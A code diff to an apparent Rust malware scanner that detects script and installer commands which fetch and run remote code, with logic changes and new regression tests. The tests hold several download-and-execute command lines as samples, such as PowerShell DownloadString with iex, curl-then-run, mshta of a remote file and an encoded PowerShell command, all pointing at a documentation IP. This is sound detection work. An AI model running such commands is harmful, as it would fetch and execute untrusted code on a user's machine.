@@ -142,11 +142,13 @@ fn only_official_sites(text: &str) -> bool {
     const SITES: &[&str] = &["google.com", "microsoft.com", "aka.ms", "windowsupdate.com", "mozilla.org", "python.org", "nodejs.org", "adobe.com", "visualstudio.com", "chocolatey.org"];
     // Pages of these companies that carry other people's files.
     const HOSTED: &[&str] = &["drive.google.com", "docs.google.com", "sites.google.com", "storage.google.com", "script.google.com", "marketplace.visualstudio.com"];
-    // Help text and comments link anywhere: when every line that fetches names its address, only those
-    // lines count. An address kept in a variable means all of them do.
-    let fetching: Vec<&str> = text.lines().filter(|l| DOWNLOADS.iter().any(|k| l.contains(k))).collect();
-    let picked = if !fetching.is_empty() && fetching.iter().all(|l| l.contains("://")) { fetching.join("\n") } else { String::new() };
-    let text = if picked.is_empty() { text } else { &picked };
+    // Help text links anywhere, so a line that only prints or remarks, and fetches nothing, is left
+    // out. Every other address counts: one good address must not vouch for a bad one elsewhere.
+    let said = |l: &&str| {
+        let l = l.trim_start_matches([' ', '\t', '@']);
+        !(["echo ", "rem ", "::", "#", "//", "write-host "].iter().any(|p| l.starts_with(p)) && !l.contains(['&', '|', ';', '`', '$']) && !DOWNLOADS.iter().any(|k| l.contains(k)))
+    };
+    let text = &text.lines().filter(said).collect::<Vec<_>>().join("\n");
     let mut hosts = text.match_indices("://").map(|(i, _)| text[i + 3..].split(|c: char| !(c.is_ascii_alphanumeric() || c == '.' || c == '-')).next().unwrap_or("")).peekable();
     hosts.peek().is_some() && hosts.all(|h| !HOSTED.contains(&h) && SITES.iter().any(|s| h == *s || h.strip_suffix(s).is_some_and(|r| r.ends_with('.'))))
 }
@@ -374,7 +376,7 @@ pub(crate) fn installer_command(line: &str) -> Vec<Finding> {
     let l = line.to_ascii_lowercase();
     // The programs that can fetch and run, as words of the command: product names and web pages in an
     // installer's properties are full of "http", "curl" and "-e".
-    let words: Vec<&str> = line.split_whitespace().map(|w| w.trim_matches(['"', '\''])).collect();
+    let words: Vec<&str> = line.split(|c: char| c.is_whitespace() || matches!(c, '&' | '|' | ';' | '(' | ')')).filter(|w| !w.is_empty()).map(|w| w.trim_matches(['"', '\''])).collect();
     let calls = |tools: &[&str]| words.iter().any(|w| {
         let w = w.rsplit(['\\', '/']).next().unwrap_or(w).to_ascii_lowercase();
         tools.contains(&w.strip_suffix(".exe").unwrap_or(&w))
@@ -386,7 +388,7 @@ pub(crate) fn installer_command(line: &str) -> Vec<Finding> {
     let web = has_web_address(&l) && !only_official_sites(&l);
     let fetches = web && strong_download_sign(&l)
         && ((calls(&["powershell", "pwsh"]) && ["downloadstring", "downloadfile", "downloaddata", "invoke-webrequest", "invoke-restmethod", "iwr ", "irm ", "start-bitstransfer"].iter().any(|k| l.contains(k)))
-            || (calls(&["curl", "wget", "bitsadmin"]) && words.iter().rposition(|w| w.starts_with("http")) > words.iter().position(|w| ["curl", "wget", "bitsadmin"].iter().any(|t| w.to_ascii_lowercase().trim_end_matches(".exe").ends_with(t))))
+            || (calls(&["curl", "wget", "bitsadmin"]) && words.iter().rposition(|w| w.to_ascii_lowercase().starts_with("http") || w.to_ascii_lowercase().contains("=http")) > words.iter().position(|w| ["curl", "wget", "bitsadmin"].iter().any(|t| w.to_ascii_lowercase().trim_end_matches(".exe").ends_with(t))))
             || (calls(&["certutil"]) && l.contains("urlcache")));
     let page = calls(&["mshta"]) && web;
     if !(encoded || fetches || page) {
@@ -401,14 +403,14 @@ pub(crate) fn installer_command(line: &str) -> Vec<Finding> {
 }
 
 /// Base64 of UTF-16 text, which is what PowerShell's `-EncodedCommand` takes: every other byte of
-/// plain Latin text is zero.
+/// a command is zero, but for the words of a comment in another script. Of other data, one in 256 is.
 fn base64_of_utf16(w: &str) -> bool {
     let value = |c: u8| b"ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789+/".iter().position(|&x| x == c).map(|p| p as u32);
     let sixes: Option<Vec<u32>> = w.trim_end_matches('=').bytes().take(400).map(value).collect();
     let Some(sixes) = sixes.filter(|s| s.len() >= 16) else { return false };
     let bytes: Vec<u8> = sixes.as_chunks::<4>().0.iter().flat_map(|c| ((c[0] << 18 | c[1] << 12 | c[2] << 6 | c[3]).to_be_bytes()[1..]).to_vec()).collect();
     let zeros = bytes.iter().skip(1).step_by(2).filter(|&&b| b == 0).count();
-    zeros * 10 >= bytes.len() / 2 * 9
+    zeros * 10 >= bytes.len() / 2 * 3
 }
 
 /// `-enc` and its short forms followed by base64.
@@ -774,6 +776,19 @@ pub(crate) mod tests {
         assert!(script_findings("install_tools.bat", node.as_bytes()).is_empty());
         let hidden = format!("$u='http://203.0.113.9/a.ps1'\niex (New-Object Net.WebClient).DownloadString($u)\n{node}");
         assert_eq!(rules(script_findings("a.ps1", hidden.as_bytes())), ["builtin.script_download_run"]);
+        // An official address in a comment vouches for nothing.
+        for bad in ["$u='http://203.0.113.9/a.ps1'\niex (New-Object Net.WebClient).DownloadString($u) # https://www.microsoft.com", "# https://www.microsoft.com\niex (New-Object Net.WebClient).DownloadString('http://203.0.113.9/a.ps1')"] {
+            assert_eq!(rules(script_findings("a.ps1", bad.as_bytes())), ["builtin.script_download_run"], "{bad}");
+        }
+        for bad in [
+            "cmd.exe /c cd %TEMP%&powershell.exe -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQA",
+            "cmd.exe /c cd %TEMP%&powershell.exe -w hidden -c \"iex (New-Object Net.WebClient).DownloadString('http://203.0.113.9/a.ps1')\"",
+            "cmd.exe /c cd %TEMP%&&curl -o a.exe http://203.0.113.9/a.exe&&cmd /c a.exe",
+            "cmd.exe /c cd c:\\&mshta http://203.0.113.9/a.hta",
+            "cmd.exe /c curl -o a.exe --url=http://203.0.113.9/a.exe",
+        ] {
+            assert_eq!(rules(installer_command(bad)), ["builtin.installer_fetches_code"], "{bad}");
+        }
         for ok in ["MobaXterm.exe -e http://curl.example/page \"curl support\" cmd /c start", "powershell.exe -e C:\\ProgramFilesAppSetup", "msiexec /i a.msi HOMEPAGE=http://a.example/x.exe curl "] {
             assert!(installer_command(ok).is_empty(), "{ok}");
         }
